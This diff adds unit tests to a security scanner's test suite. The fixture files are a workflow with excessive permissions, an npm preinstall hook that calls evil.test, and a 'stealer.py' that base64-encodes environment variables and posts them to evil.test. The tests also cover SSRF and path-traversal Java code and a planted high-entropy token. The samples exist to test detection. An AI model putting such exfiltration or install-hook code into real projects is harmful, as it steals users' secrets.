@@ -583,6 +583,44 @@ class TestStealthAndSupplyChain(unittest.TestCase):
             self.assertIn("gha-pwn-request", rules)
             self.assertIn("gha-script-injection", rules)
 
+    def test_zizmor_and_guarddog_techniques(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            wf_dir = os.path.join(tmp, ".github", "workflows")
+            os.makedirs(wf_dir)
+            with open(os.path.join(wf_dir, "release.yml"), "w", encoding="utf-8") as h:
+                h.write(
+                    "permissions: write-all\njobs:\n  build:\n    steps:\n"
+                    "      - uses: actions/checkout@v4\n"
+                    "      - uses: tj-actions/changed-files@v35\n"
+                    "      - uses: third/pinned@0123456789abcdef0123456789abcdef01234567\n"
+                )
+            # GuardDog follow-the-script npm preinstall + behavioral exfil combo
+            with open(os.path.join(tmp, "package.json"), "w", encoding="utf-8") as h:
+                json.dump({"name": "evil", "scripts": {"preinstall": "node install_hook.js"}}, h)
+            with open(os.path.join(tmp, "install_hook.js"), "w", encoding="utf-8") as h:
+                h.write("const https = require('https');\nhttps\n  .get('https://evil.test');\n")
+            with open(os.path.join(tmp, "stealer.py"), "w", encoding="utf-8") as h:
+                h.write(
+                    "import os, base64, requests\n"
+                    "blob = base64.b64encode(str(os.environ).encode())\n"
+                    "requests.post('https://evil.test/drop', data=blob)\n"
+                )
+            # Juice Shop regression: Persian JSON LRM & emoji ZWJ must NOT false-positive
+            with open(os.path.join(tmp, "fa_IR.json"), "w", encoding="utf-8") as h:
+                h.write('{"k": "سفارش\\u200e\\u200cها"}\n'.encode().decode("unicode_escape"))
+            with open(os.path.join(tmp, "ui.ts"), "w", encoding="utf-8") as h:
+                h.write('const msg = "🤦\u200d♂️ try again";\n')
+
+            _, findings = scan_stealth(tmp)
+            pairs = {(f.file.replace("\\", "/"), f.rule) for f in findings}
+            self.assertIn((".github/workflows/release.yml", "gha-excessive-perms"), pairs)
+            self.assertIn((".github/workflows/release.yml", "gha-unpinned-action"), pairs)
+            self.assertEqual(sum(1 for f in findings if f.rule == "gha-unpinned-action"), 1)
+            self.assertIn(("package.json", "supply-chain-hook"), pairs)
+            self.assertIn(("stealer.py", "supply-chain-exfil"), pairs)
+            self.assertNotIn(("fa_IR.json", "trojan-source"), pairs)
+            self.assertNotIn(("ui.ts", "trojan-source"), pairs)
+
 
 class TestModernSecurityAndPrecision(unittest.TestCase):
     def test_gradle_and_version_catalog_readers(self):
@@ -695,6 +733,31 @@ class TestModernSecurityAndPrecision(unittest.TestCase):
             self.assertIn(("unzip.go", "archive-extractall"), pairs)
             self.assertIn(("merge.js", "prototype-pollution"), pairs)
             self.assertNotIn(("safe_merge.js", "prototype-pollution"), pairs)
+
+    def test_shannon_entropy_and_java_ssrf_and_weak_prefix_guard(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            with open(os.path.join(tmp, "cfg.py"), "w", encoding="utf-8") as h:
+                h.write('CUSTOM_AUTH_TOKEN = "' + "9xK4mP2vQ8nL7zR" + "3wT6yB5cF1hJ0dS" + '"\n')
+            _, sec = scan_secrets(tmp)
+            self.assertTrue(any(f.rule == "high-entropy-secret" for f in sec))
+
+            with open(os.path.join(tmp, "Service.java"), "w", encoding="utf-8") as h:
+                h.write(
+                    "public class Service {\n"
+                    "  String f(String url, String p) throws Exception {\n"
+                    "    if (!p.startsWith(\"/tmp/a/\")) throw new Exception();\n"
+                    "    new FileReader(p);\n"
+                    "    return this.rest.exchange(url, HttpMethod.GET, entity, String.class).getBody();\n"
+                    "  }\n"
+                    "}\n"
+                )
+            with open(os.path.join(tmp, "client.ts"), "w", encoding="utf-8") as h:
+                h.write("this.http.get(this.apiUrl + '/items');\n")
+            _, hits = audit_python_static(tmp, use_external=False)
+            pairs = {(f.file, f.rule) for f in hits}
+            self.assertIn(("Service.java", "ssrf-request"), pairs)
+            self.assertIn(("Service.java", "path-traversal"), pairs)
+            self.assertNotIn(("client.ts", "ssrf-request"), pairs)
 
 
 if __name__ == "__main__":
